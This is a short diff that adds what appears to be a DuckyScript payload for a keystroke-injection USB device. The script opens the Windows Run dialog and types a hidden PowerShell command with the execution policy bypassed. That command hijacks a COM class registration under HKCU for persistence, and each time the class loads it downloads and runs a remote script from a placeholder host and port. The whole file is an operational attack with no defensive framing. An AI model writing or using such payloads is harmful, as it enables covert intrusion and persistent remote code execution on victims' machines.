@@ -1,0 +1,11 @@
+DEFAULTDELAY 20
+DELAY 1800
+GUI r
+DELAY 700
+STRING powershell -w hidden -nop -ep bypass -c "New-Item
+STRING  'HKCU:\Software\Classes\CLSID\{0002DF01-0000-0000-C000-000000000046}\LocalServer32'
+STRING  -Force|Out-Null;Set-ItemProperty
+STRING  'HKCU:\Software\Classes\CLSID\{0002DF01-0000-0000-C000-000000000046}\LocalServer32'
+STRING  '(default)' 'powershell -w hidden -nop -ep bypass -c IEX((New-Object
+STRING  Net.WebClient).DownloadString(''http://#IP#:#PORT#/s.ps1''))'"
+ENTER
